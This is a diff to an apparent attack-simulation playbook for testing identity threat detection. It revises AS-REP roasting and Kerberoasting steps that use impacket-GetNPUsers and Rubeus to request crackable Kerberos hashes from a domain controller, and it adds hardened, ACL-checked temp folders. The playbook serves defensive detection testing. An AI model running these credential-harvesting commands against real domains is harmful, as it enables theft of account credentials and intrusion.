@@ -68,11 +68,12 @@ setspn -Q */* ; Get-ADUser -Filter {ServicePrincipalName -like '*'} -Properties 
 `id: step-02` · identity `root` · [`T1558.004`](https://attack.mitre.org/techniques/T1558/004/) · platforms `linux` `windows` · descends from `step-01` via `shared_entity`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 echo '[ITDR-006] AS-REP Roast — helpdesk-admin (DoesNotRequirePreAuth)';
 DC_IP="${CORTEXSIM_DC_IP:-10.0.10.10}";
 DOMAIN="${CORTEXSIM_DOMAIN:-cortexsim.local}";
-printf 'helpdesk-admin\n' > /tmp/cortexsim_itdr006_users.txt;
-impacket-GetNPUsers "$DOMAIN/" -no-pass -usersfile /tmp/cortexsim_itdr006_users.txt -dc-ip "$DC_IP" -request -format hashcat 2>&1 | tee /tmp/cortexsim_itdr006_asrep.txt | head -10 || echo '[*] demo-mode: no AS-REP returned';
+printf 'helpdesk-admin\n' > "$C/cortexsim_itdr006_users.txt";
+impacket-GetNPUsers "$DOMAIN/" -no-pass -usersfile "$C/cortexsim_itdr006_users.txt" -dc-ip "$DC_IP" -request -format hashcat 2>&1 | tee "$C/cortexsim_itdr006_asrep.txt" | head -10 || echo '[*] demo-mode: no AS-REP returned';
 echo '[*] ITDR should flag an AS-REQ/4768 for a pre-auth-disabled account'
 ```
 
@@ -81,13 +82,28 @@ echo '[*] ITDR should flag an AS-REQ/4768 for a pre-auth-disabled account'
 **windows**
 
 ```bash
-$d = Join-Path $env:TEMP 'cortexsim-itdr006'
-New-Item -ItemType Directory -Force -Path $d | Out-Null
+$sandbox = Join-Path $env:TEMP 'cortexsim-itdr006'
+# Windows form of the R2a rule. Whatever is at the path goes (rmdir removes a junction,
+# not its target), then the folder is made WITH its ACL in one call, so no other account
+# can open it in between: SYSTEM, Administrators, this account and a marker ACE no other
+# folder carries. The Get-Acl below refuses anything that was there first; a later step
+# tells this folder from a planted one with the same Get-Acl.
+if (Test-Path -LiteralPath $sandbox) { cmd.exe /c rmdir /s /q "$sandbox" }
+$me = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+$sd = New-Object System.Security.AccessControl.DirectorySecurity
+$sd.SetSecurityDescriptorSddlForm("D:P(A;OICI;FA;;;SY)(A;OICI;FA;;;BA)(A;OICI;FA;;;$me)(A;;0x1;;;S-1-9-4243-2006)", [System.Security.AccessControl.AccessControlSections]::Access)
+$null = [System.IO.Directory]::CreateDirectory($sandbox, $sd)
+$acl = Get-Acl -LiteralPath $sandbox -ErrorAction SilentlyContinue
+$ids = if ($acl) { @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]) | ForEach-Object { $_.IdentityReference.Value }) } else { @() }
+if (-not ($acl -and $acl.AreAccessRulesProtected -and (@('S-1-5-18', 'S-1-5-32-544', $me) -contains $acl.GetOwner([System.Security.Principal.SecurityIdentifier]).Value) -and ($ids -contains 'S-1-9-4243-2006') -and -not ($ids | Where-Object { $_ -notin 'S-1-5-18', 'S-1-5-32-544', $me, 'S-1-9-4243-2006' }))) { Write-Error "sandbox $sandbox could not be created fresh: something else is at that path"; exit 1 }
+if (Get-ChildItem -LiteralPath $sandbox -Force) { Write-Error "sandbox $sandbox is not empty: something else is at that path"; exit 1 }
+$d = $sandbox
 $out = Join-Path $d 'asrep.txt'
 Rubeus.exe asreproast /user:helpdesk-admin /format:hashcat "/outfile:$out"
 $rc = $LASTEXITCODE
 $n = if (Test-Path -LiteralPath $out) { @(Get-Content -LiteralPath $out).Count } else { 0 }
-Remove-Item -Recurse -Force $d
+# The folder stays for step-03; the hashes do not.
+Remove-Item -Force -ErrorAction SilentlyContinue -LiteralPath $out
 if ($rc -ne 0) { Write-Error "Rubeus asreproast exited $rc"; exit $rc }
 Write-Output "cortexsim-itdr006-asrep-roast hashes=$n (file deleted in-step)"
 ```
@@ -117,13 +133,21 @@ echo '[*] ITDR should flag a 4769 TGS-REQ RC4 burst for >=3 distinct SPNs from o
 **windows**
 
 ```bash
-$d = Join-Path $env:TEMP 'cortexsim-itdr006'
-New-Item -ItemType Directory -Force -Path $d | Out-Null
+$sandbox = Join-Path $env:TEMP 'cortexsim-itdr006'
+# One Get-Acl: owned by SYSTEM, Administrators or this account, a protected DACL of only
+# SYSTEM, Administrators, this account and this sandbox's marker. A planted folder fails on
+# its owner, a junction on its owner or its missing marker, so swapping the two cannot pass.
+$me = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+$acl = Get-Acl -LiteralPath $sandbox -ErrorAction SilentlyContinue
+$ids = if ($acl) { @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]) | ForEach-Object { $_.IdentityReference.Value }) } else { @() }
+if (-not ($acl -and $acl.AreAccessRulesProtected -and (@('S-1-5-18', 'S-1-5-32-544', $me) -contains $acl.GetOwner([System.Security.Principal.SecurityIdentifier]).Value) -and ($ids -contains 'S-1-9-4243-2006') -and -not ($ids | Where-Object { $_ -notin 'S-1-5-18', 'S-1-5-32-544', $me, 'S-1-9-4243-2006' }))) { Write-Error "sandbox $sandbox is missing or not ours: step-02 did not complete"; exit 1 }
+$d = $sandbox
 $out = Join-Path $d 'tgs.txt'
 Rubeus.exe kerberoast /rc4opsec "/outfile:$out"
 $rc = $LASTEXITCODE
 $n = if (Test-Path -LiteralPath $out) { @(Get-Content -LiteralPath $out).Count } else { 0 }
-Remove-Item -Recurse -Force $d
+# Directory.Delete leaves $LASTEXITCODE alone and never follows a junction.
+[System.IO.Directory]::Delete($d, $true)
 if ($rc -ne 0) { Write-Error "Rubeus kerberoast exited $rc"; exit $rc }
 Write-Output "cortexsim-itdr006-kerberoast hashes=$n (file deleted in-step)"
 ```
@@ -151,7 +175,7 @@ Write-Output "cortexsim-itdr006-kerberoast hashes=$n (file deleted in-step)"
 ## Cleanup
 
 ```bash
-rm -f /tmp/cortexsim_itdr006_users.txt /tmp/cortexsim_itdr006_asrep.txt /tmp/cortexsim_itdr006_tgs.txt
+rm -f /tmp/cortexsim_itdr006_tgs.txt
 cmd.exe /c if exist "%TEMP%\cortexsim-itdr006" rd /s /q "%TEMP%\cortexsim-itdr006"
 echo '[CortexSim] SIM-ITDR-006 cleanup complete'
 ```
